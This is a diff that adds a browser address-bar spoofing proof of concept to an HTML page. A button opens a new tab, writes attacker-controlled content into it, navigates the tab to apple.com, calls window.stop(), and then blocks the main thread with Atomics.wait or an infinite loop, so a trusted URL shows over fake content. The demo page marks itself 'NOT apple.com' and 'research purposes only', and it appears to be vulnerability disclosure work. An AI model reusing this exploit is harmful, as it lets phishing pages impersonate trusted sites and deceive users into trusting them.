@@ -1,54 +1,91 @@
+<h1>Window.stop</h1>
+<br>
 
-<!DOCTYPE html>
-<html>
-<head>
-    <meta name="viewport" content="width=device-width, initial-scale=1">
-    <title>Address Bar Spoofing</title>
+<button style="font-size: 30px;" onclick="spoof()">Button</button>
 
-    <style>
-        * {
-            box-sizing: border-box;
-        }
+<script>
+    function spoof() {
+        const tab = window.open("about:blank", "_blank");
 
-        body {
-            margin: 0;
-            min-height: 100vh;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            background: #fff;
-            color: #171717;
-            font-family: Arial, sans-serif;
-            text-align: center;
-        }
+        if (!tab) return;
 
-        .container {
-            padding: 20px;
-        }
+        //Content
+        tab.document.write(`
+        <!DOCTYPE html>
+        <html>
+        <head>
+            <meta name="viewport" content="width=device-width, initial-scale=1">
+            <title>Address Bar Spoofing</title>
 
-        h1 {
-            font-size: clamp(28px, 5vw, 42px);
-            margin: 10px 0;
-            letter-spacing: -1px;
-        }
+            <style>
+                * {
+                    box-sizing: border-box;
+                }
 
-        .warning {
-            color: #e04444;
-        }
+                body {
+                    margin: 0;
+                    min-height: 100vh;
+                    display: flex;
+                    align-items: center;
+                    justify-content: center;
+                    background: #fff;
+                    color: #171717;
+                    font-family: Arial, sans-serif;
+                    text-align: center;
+                }
 
-        p {
-            color: #777;
-            font-size: 14px;
-            margin-top: 18px;
-        }
-    </style>
-</head>
+                .container {
+                    padding: 20px;
+                }
 
-<body>
-    <div class="container">
-        <h1>Address Bar Spoofing</h1>
-        <h1 class="warning">This is NOT apple.com</h1>
-        <p>Browser security demonstration · Research purposes only</p>
-    </div>
-</body>
-</html>
+                h1 {
+                    font-size: clamp(28px, 5vw, 42px);
+                    margin: 10px 0;
+                    letter-spacing: -1px;
+                }
+
+                .warning {
+                    color: #e04444;
+                }
+
+                p {
+                    color: #777;
+                    font-size: 14px;
+                    margin-top: 18px;
+                }
+            </style>
+        </head>
+
+        <body>
+            <div class="container">
+                <h1>Address Bar Spoofing</h1>
+                <h1 class="warning">This is NOT apple.com</h1>
+                <p>Browser security demonstration · Research purposes only</p>
+            </div>
+        </body>
+        </html>
+        `);
+        tab.document.close()
+
+        // Trigger Attack
+        setTimeout(() => {
+            tab.location.href = 'https://apple.com/'
+        }, 1);
+
+        setTimeout(() => {
+            try{
+                tab.stop();
+
+            } catch (e){}
+
+            try {
+            const sab = new                                                                                                                                                                              SharedArrayBuffer(4);
+            const view = new Int32Array(sab);
+
+            Atomics.wait(view, 0, 0, 9999999)
+            } catch (e) {
+                while(true) {}
+            }
+        }, 100);
+    }
+</script>
